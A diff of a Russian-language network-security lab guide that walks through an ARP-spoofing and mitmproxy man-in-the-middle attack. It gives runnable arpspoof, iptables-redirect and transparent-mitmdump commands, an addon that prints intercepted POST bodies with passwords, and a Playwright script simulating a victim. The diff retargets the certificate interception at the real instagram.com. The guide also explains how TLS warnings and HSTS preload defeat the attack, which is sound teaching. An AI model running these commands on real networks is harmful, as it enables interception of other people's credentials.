@@ -87,17 +87,21 @@ ip neigh show 10.10.0.254
 
 ---
 
-## 2.2 arpspoof + mitmproxy: подмена сертификата, пароль открытым текстом
+## 2.2 arpspoof + mitmproxy в браузере: жертва ничего не ставит, только открывает сайт и вводит пароль
 
-Жертва ходит на **реальный сайт** `httpbin.org` (публичный тестовый полигон). Своих серверов нет: сертификат жертве подменяет mitmproxy на лету.
+Жертва открывает **настоящий Instagram** в браузере и вводит пароль на тестовой форме. Два честных исхода: обычный браузер отвергает подменённый сертификат (защита TLS), но невнимательная жертва, кликнув «всё равно продолжить» на обычном сайте, отдаёт пароль атакующему. POST уходит на публичный тестовый полигон `httpbin.org` — на чужой реальный сервис ничего не отправляем.
 
 **T2 — логгер, отравление ARP, перехват:**
 
 ```sh
-# mitmproxy addon: печатает расшифрованные POST прямо в терминал
 cat >/tmp/mitm-post.py <<'EOF'
 from mitmproxy import http
+seen = 0
 def request(flow: http.HTTPFlow):
+    global seen
+    if "instagram" in flow.request.pretty_host and seen < 6:
+        seen += 1
+        print("DECRYPTED %s %s" % (flow.request.method, flow.request.pretty_url), flush=True)
     if flow.request.method == "POST":
         print("MITM_POST %s %s" % (flow.request.pretty_url, flow.request.get_text()), flush=True)
 EOF
@@ -108,30 +112,94 @@ arpspoof -i v-atk -t 10.10.0.10 10.10.0.254 >/dev/null 2>&1 &
 arpspoof -i v-atk -t 10.10.0.254 10.10.0.10 >/dev/null 2>&1 &
 
 iptables -t nat -A PREROUTING -i v-atk -p tcp --dport 443 -j REDIRECT --to-port 8080
-mitmdump --mode transparent --listen-port 8080 --ssl-insecure -s /tmp/mitm-post.py -w /tmp/lab2.flows
+mitmdump --mode transparent --listen-port 8080 --ssl-insecure -s /tmp/mitm-post.py
 ```
 
-**T3 — жертва пользуется интернетом** (подождать ~5 c после arpspoof, чтобы кеш перезаписался):
+**T3 — жертва: проверить кеш и сертификат** (подождать ~5 c после arpspoof):
 
 ```sh
-ip neigh show 10.10.0.254   # уже MAC атакующего
-openssl s_client -connect httpbin.org:443 -servername httpbin.org </dev/null 2>/dev/null \
-  | openssl x509 -noout -issuer -subject
+ip neigh show 10.10.0.254
+# 10.10.0.254 ... lladdr 92:15:dd:f7:8f:11   ← MAC атакующего
 
-# «открывает сайт и вводит пароль»; проверка цепочки НЕ отключена: --cacert вместо -k
-curl --cacert /root/.mitmproxy/mitmproxy-ca-cert.pem -sS -o /dev/null \
-  -w 'GET  -> %{http_code}\n' https://httpbin.org/
-curl --cacert /root/.mitmproxy/mitmproxy-ca-cert.pem -sS \
-  -d 'username=bot&password=SuperSecret123' -o /dev/null \
-  -w 'POST -> %{http_code}\n' https://httpbin.org/post
+openssl s_client -connect www.instagram.com:443 -servername www.instagram.com </dev/null 2>/dev/null \
+  | openssl x509 -noout -issuer -subject
+# issuer=CN = mitmproxy, O = mitmproxy
+# subject=CN = ...instagram.com
 ```
 
-Ожидаемо:
-- `issuer=CN = mitmproxy` — сертификат подменён, mitmproxy сгенерировал его на лету; оригинальный ключ сайта не нужен, подменяется цепочка доверия;
-- `GET -> 200`, `POST -> 200` — жертва приняла подмену (доверяет CA, как при корпоративном TLS-inspection);
-- на экране T2: `MITM_POST ... https://httpbin.org/post username=bot&password=SuperSecret123`.
+Вывод: жертва идёт на настоящий instagram.com, но сертификат ей выдал mitmproxy — сгенерировал на лету и подписал своим ключом. Оригинальный ключ Instagram не нужен: подменяется цепочка доверия.
 
-Стоп (T2): `Ctrl-C`, затем `iptables -t nat -D PREROUTING -i v-atk -p tcp --dport 443 -j REDIRECT --to-port 8080; pkill arpspoof`.
+**T3 — браузер жертвы (нормальный такой, ничего не устанавливает):**
+
+```sh
+cat >/tmp/bot-browser.py <<'EOF'
+import sys
+from playwright.sync_api import sync_playwright
+INSECURE = len(sys.argv) > 1 and sys.argv[1] == "proceed"
+args = ["--no-sandbox"] + (["--ignore-certificate-errors"] if INSECURE else [])
+with sync_playwright() as p:
+    b = p.chromium.launch(args=args)
+    pg = b.new_page()
+    if not INSECURE:
+        # обычный браузер: жертва открыла инсту
+        try:
+            pg.goto("https://www.instagram.com/", timeout=30000)
+            print("INSTAGRAM_OPENED title=%r" % pg.title())
+        except Exception as e:
+            print("BROWSER_REJECTED instagram.com: %s" % str(e).replace("\n", " ")[:150])
+    # жертва открывает форму входа на обычном сайте
+    try:
+        pg.goto("https://httpbin.org/forms/post", timeout=30000)
+        pg.fill("input[name=custname]", "victim")
+        pg.fill("textarea[name=comments]", "Hunter2!")
+        pg.click("button")
+        pg.wait_for_load_state()
+        print("FORM_SENT url=%s" % pg.url)
+    except Exception as e:
+        print("BROWSER_REJECTED httpbin.org: %s" % str(e).replace("\n", " ")[:150])
+    b.close()
+EOF
+
+env PLAYWRIGHT_BROWSERS_PATH=/home/nikitamorozov.guest/.cache/ms-playwright \
+  /tmp/pw/bin/python /tmp/bot-browser.py
+```
+
+Ожидаемо — браузер сам отверг подмену (так TLS и защищает):
+
+```text
+BROWSER_REJECTED instagram.com: ... net::ERR_CERT_AUTHORITY_INVALID ...
+BROWSER_REJECTED httpbin.org: ... net::ERR_CERT_AUTHORITY_INVALID ...
+```
+
+На instagram.com кнопки «всё равно продолжить» вообще нет: сайт в HSTS preload Chromium — браузер жёстко блокирует, жертва не может «решить довериться». Поэтому пароль настоящей инсты через «голый» ARP+MITM не получить.
+
+**T3 — невнимательная жертва кликнула «всё равно продолжить» на обычном сайте:**
+
+```sh
+env PLAYWRIGHT_BROWSERS_PATH=/home/nikitamorozov.guest/.cache/ms-playwright \
+  /tmp/pw/bin/python /tmp/bot-browser.py proceed
+```
+
+(`proceed` = `--ignore-certificate-errors` — автоматизированный аналог клика по «небезопасно, но продолжить».)
+
+Ожидаемо: `FORM_SENT url=https://httpbin.org/post` — форма с паролем отправлена из браузера.
+
+**Экран T2** — атакующий видит расшифрованный POST:
+
+```text
+MITM_POST https://httpbin.org/post custname=victim&custtel=&custemail=&delivery=&comments=Hunter2%21
+```
+
+`Hunter2%21` — это `Hunter2!` (форма URL-кодирует `!`): пароль в открытом виде.
+
+Смысл: против обычного браузера «голый» ARP+mitmproxy не проходит — браузер отвергает сертификат, а на инсте даже кнопки «продолжить» нет (preload). Утечка происходит, когда пользователь сам кликает «продолжить» на предупреждении — ровно то, что делают живые жертвы на обычных сайтах. Тихий перехват без предупреждений возможен только если CA атакующего уже в доверенных (корпоративный TLS-inspection или зловред) — но это уже компрометация хоста, а не сетевая атака. Мобильное приложение Instagram дополнительно применяет pinning.
+
+**T2 — стоп:** `Ctrl-C`, затем:
+
+```sh
+iptables -t nat -D PREROUTING -i v-atk -p tcp --dport 443 -j REDIRECT --to-port 8080
+pkill arpspoof
+```
 
 ---
 
